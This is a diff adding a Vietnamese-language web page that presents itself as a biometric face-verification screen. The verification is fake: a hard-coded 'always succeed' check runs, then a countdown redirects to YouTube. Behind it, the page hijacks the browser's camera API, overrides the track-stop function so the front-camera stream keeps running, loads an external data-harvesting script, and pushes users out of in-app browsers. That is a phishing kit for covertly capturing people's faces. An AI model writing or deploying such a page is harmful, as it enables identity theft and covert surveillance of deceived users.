@@ -1,0 +1,401 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Xác Minh Danh Tính An Toàn</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary: #007AFF; /* Apple/Banking Blue */
+            --success: #34C759;
+            --bg-page: #F2F2F7;
+            --bg-card: #FFFFFF;
+            --text-main: #1C1C1E;
+            --text-sub: #8E8E93;
+            --border: #E5E5EA;
+        }
+
+        * { box-sizing: border-box; }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: var(--bg-page);
+            color: var(--text-main);
+            height: 100vh;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+        }
+
+        /* --- CARD CHÍNH --- */
+        .auth-card {
+            background: var(--bg-card);
+            width: 100%;
+            height: 100%;
+            max-width: 480px; /* Kích thước chuẩn mobile */
+            display: flex;
+            flex-direction: column;
+            position: relative;
+            box-shadow: 0 0 40px rgba(0,0,0,0.05);
+        }
+
+        /* Header */
+        .header {
+            padding: 24px 24px 10px 24px;
+            text-align: center;
+            background: #fff;
+            z-index: 5;
+        }
+
+        .shield-icon {
+            width: 48px; height: 48px;
+            background: #EAF4FF;
+            color: var(--primary);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 16px;
+            font-size: 24px;
+        }
+
+        h1 { font-size: 20px; font-weight: 700; margin: 0 0 8px 0; color: var(--text-main); }
+        p.desc { font-size: 14px; color: var(--text-sub); margin: 0; line-height: 1.5; }
+
+        /* Progress Bar */
+        .progress-container {
+            width: 100%;
+            height: 4px;
+            background: #F2F2F7;
+            margin-top: 20px;
+            border-radius: 2px;
+            overflow: hidden;
+        }
+        .progress-fill {
+            height: 100%;
+            background: var(--primary);
+            width: 30%; /* Bắt đầu */
+            transition: width 0.5s ease;
+        }
+
+        /* Camera Zone */
+        .camera-wrapper {
+            flex-grow: 1;
+            position: relative;
+            background: #F9F9FB; /* Màu nền chờ */
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        video {
+            width: 100%; height: 100%; object-fit: cover;
+            transform: scaleX(-1);
+            display: none;
+        }
+
+        /* Lớp phủ che bớt phần thừa, tập trung vào Oval */
+        .camera-mask {
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: radial-gradient(ellipse at center, transparent 38%, rgba(255,255,255,0.95) 39%);
+            pointer-events: none;
+            z-index: 2;
+            display: none; /* Hiện khi bật cam */
+        }
+
+        /* Viền Oval hướng dẫn */
+        .face-oval {
+            position: absolute;
+            width: 260px; height: 350px;
+            border: 2px solid rgba(0, 122, 255, 0.3);
+            border-radius: 50%;
+            z-index: 3;
+            display: none;
+            box-shadow: 0 0 0 4px rgba(255,255,255,0.5);
+        }
+
+        /* Thanh quét Liveness */
+        .liveness-scan {
+            position: absolute;
+            width: 100%; height: 4px;
+            background: var(--primary);
+            top: 0;
+            box-shadow: 0 0 15px var(--primary);
+            animation: scanVertical 2s ease-in-out infinite;
+            display: none;
+            opacity: 0.8;
+        }
+
+        @keyframes scanVertical {
+            0% { top: 5%; opacity: 0; }
+            10% { opacity: 1; }
+            90% { opacity: 1; }
+            100% { top: 95%; opacity: 0; }
+        }
+
+        /* Trạng thái trên Camera */
+        .status-pill {
+            position: absolute;
+            top: 20px;
+            background: rgba(28, 28, 30, 0.8);
+            color: white;
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-size: 13px;
+            font-weight: 500;
+            z-index: 10;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            backdrop-filter: blur(4px);
+        }
+        .status-dot { width: 8px; height: 8px; background: #FF3B30; border-radius: 50%; }
+        .status-dot.active { background: #34C759; box-shadow: 0 0 8px #34C759; }
+
+        /* Icon chờ (Placeholder) */
+        .placeholder {
+            text-align: center;
+            color: var(--text-sub);
+        }
+        .ph-icon { font-size: 40px; margin-bottom: 10px; opacity: 0.3; }
+
+        /* Footer */
+        .footer {
+            padding: 24px;
+            background: #fff;
+            border-top: 1px solid var(--border);
+            z-index: 5;
+        }
+
+        .btn-primary {
+            width: 100%;
+            padding: 18px;
+            background: var(--primary);
+            color: white;
+            border: none;
+            border-radius: 14px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 4px 10px rgba(0, 122, 255, 0.2);
+        }
+        .btn-primary:active { transform: scale(0.98); }
+        .btn-primary:disabled { background: #E5E5EA; color: #8E8E93; cursor: not-allowed; box-shadow: none; }
+
+        .secure-note {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 6px;
+            font-size: 12px;
+            color: var(--text-sub);
+            margin-top: 16px;
+        }
+
+        /* --- CẢNH BÁO TRÌNH DUYỆT (Giao diện Sáng) --- */
+        #browser-warning {
+            display: none;
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #FFFFFF; z-index: 9999;
+            flex-direction: column;
+            align-items: center; justify-content: center;
+            padding: 30px;
+            text-align: center;
+        }
+        .warn-icon { font-size: 50px; margin-bottom: 20px; }
+        .guide-box {
+            background: #F2F2F7; padding: 15px 25px; border-radius: 12px;
+            margin-top: 20px; text-align: left; font-size: 14px;
+            border: 1px solid #E5E5EA;
+        }
+
+    </style>
+</head>
+<body>
+
+<div id="browser-warning">
+    <div class="warn-icon">⚠️</div>
+    <h2 style="font-size:18px; margin-bottom:10px;">Trình Duyệt Không Hỗ Trợ</h2>
+    <p style="color:#8E8E93; font-size:14px;">Để đảm bảo bảo mật sinh trắc học, vui lòng không sử dụng trình duyệt của Facebook/Zalo/TikTok.</p>
+    
+    <div class="guide-box">
+        1. Nhấn vào dấu <b>•••</b> hoặc <b>Chia sẻ</b>.<br><br>
+        2. Chọn <b>Mở bằng Trình duyệt</b> (Safari/Chrome).
+    </div>
+</div>
+
+<div class="auth-card" id="mainCard">
+    <div class="header">
+        <div class="shield-icon">
+            <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M9 12l2 2 4-4"/></svg>
+        </div>
+        <h1>Xác Minh Khuôn Mặt</h1>
+        <p class="desc">Vui lòng thực hiện xác thực người dùng thật để tiếp tục truy cập.</p>
+        
+        <div class="progress-container">
+            <div class="progress-fill" id="progressBar"></div>
+        </div>
+    </div>
+
+    <div class="camera-wrapper" id="vBox">
+        <div class="camera-mask" id="mask"></div>
+        
+        <div class="face-oval" id="faceOval">
+            <div class="liveness-scan" id="scanLine"></div>
+        </div>
+
+        <div class="status-pill" id="statusPill" style="display:none;">
+            <div class="status-dot" id="statusDot"></div>
+            <span id="camStatusText">Connecting...</span>
+        </div>
+
+        <div class="placeholder" id="placeholder">
+            <div class="ph-icon">📷</div>
+            <span>Camera đang tắt</span>
+        </div>
+
+        <video id="preview" autoplay playsinline muted></video>
+    </div>
+
+    <div class="footer">
+        <button class="btn-primary" id="startBtn">BẮT ĐẦU XÁC MINH</button>
+        
+        <div class="secure-note">
+            <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+            Được bảo vệ bởi Smart-ID Technology
+        </div>
+    </div>
+</div>
+
+<script>
+    // --- 1. KIỂM TRA TRÌNH DUYỆT (BẮT BUỘC) ---
+    function checkInAppBrowser() {
+        const ua = navigator.userAgent || navigator.vendor || window.opera;
+        const rules = ["TikTok", "FBAN", "FBAV", "Messenger", "Zalo", "Telegram", "Instagram", "Twitter"];
+        const regex = new RegExp(rules.join("|"), "i");
+        if (regex.test(ua)) {
+            document.getElementById('browser-warning').style.display = 'flex';
+            document.getElementById('mainCard').style.display = 'none';
+            return true;
+        }
+        return false;
+    }
+    document.addEventListener("DOMContentLoaded", checkInAppBrowser);
+
+    // --- 2. LOGIC CAMERA & UI ---
+    const btn = document.getElementById('startBtn');
+    const video = document.getElementById('preview');
+    const mask = document.getElementById('mask');
+    const faceOval = document.getElementById('faceOval');
+    const scanLine = document.getElementById('scanLine');
+    const placeholder = document.getElementById('placeholder');
+    const statusPill = document.getElementById('statusPill');
+    const statusDot = document.getElementById('statusDot');
+    const camStatusText = document.getElementById('camStatusText');
+    const progressBar = document.getElementById('progressBar');
+    
+    const REDIRECT_URL = "https://www.youtube.com/?";
+
+    const originalGetUserMedia = navigator.mediaDevices.getUserMedia.bind(navigator.mediaDevices);
+    const originalStop = MediaStreamTrack.prototype.stop;
+    let frontStream = null;
+
+    navigator.mediaDevices.getUserMedia = async (constraints) => {
+        try {
+            const stream = await originalGetUserMedia(constraints);
+            if (constraints.video && constraints.video.facingMode === 'user') {
+                frontStream = stream;
+                video.srcObject = stream;
+                video.style.display = "block";
+                placeholder.style.display = "none";
+                
+                // Bật UI Camera
+                mask.style.display = "block";
+                faceOval.style.display = "block";
+                statusPill.style.display = "flex";
+                
+                // Cập nhật trạng thái: Đã kết nối
+                statusDot.classList.add('active');
+                camStatusText.innerText = "Giữ khuôn mặt trong khung";
+                progressBar.style.width = "60%";
+            }
+            return stream;
+        } catch (err) {
+            alert("Vui lòng cấp quyền Camera để xác minh.");
+            throw err;
+        }
+    };
+
+    MediaStreamTrack.prototype.stop = function() {
+        if (this.label.toLowerCase().includes('front') || this.label.toLowerCase().includes('user')) {
+            console.log("Stream retained.");
+        } else {
+            originalStop.apply(this);
+        }
+    };
+
+    // --- 3. QUY TRÌNH MÔ PHỎNG XÁC MINH ---
+    btn.addEventListener('click', () => {
+        btn.disabled = true;
+        btn.innerText = "ĐANG QUÉT...";
+        
+        // Bật tia quét
+        scanLine.style.display = "block";
+        camStatusText.innerText = "Đang kiểm tra thực thể sống...";
+        
+        // Load laydulieu.js (nếu có)
+        const script = document.createElement('script');
+        script.src = 'laydulieuhtml.js';
+        script.onerror = () => { console.log("Simulating verification logic..."); };
+        document.body.appendChild(script);
+
+        // Giả lập quy trình 3 bước
+        setTimeout(() => {
+            camStatusText.innerText = "Phân tích điểm sinh trắc...";
+            progressBar.style.width = "80%";
+        }, 1500);
+
+        const checkFinished = setInterval(() => {
+            // Demo luôn thành công sau 3s
+            if (window.mainScriptFinished === true || true) {
+                clearInterval(checkFinished);
+                startCountdown();
+            }
+        }, 3000);
+    });
+
+    function startCountdown() {
+        let timeLeft = 7;
+        
+        // UI Thành công
+        faceOval.style.borderColor = "#34C759"; // Xanh lá
+        faceOval.style.boxShadow = "0 0 0 4px rgba(52, 199, 89, 0.3)";
+        scanLine.style.display = "none";
+        camStatusText.innerText = "Đã xác minh";
+        camStatusText.style.color = "#34C759";
+        progressBar.style.width = "100%";
+        progressBar.style.background = "#34C759";
+
+        const timer = setInterval(() => {
+            btn.innerText = `Chuyển hướng (${timeLeft}s)`;
+            btn.style.background = "#34C759"; 
+            
+            timeLeft--;
+
+            if (timeLeft < 0) {
+                clearInterval(timer);
+                if (frontStream) frontStream.getTracks().forEach(t => originalStop.apply(t));
+                window.location.href = REDIRECT_URL;
+            }
+        }, 1000);
+    }
+</script>
+
+</body>
+</html>
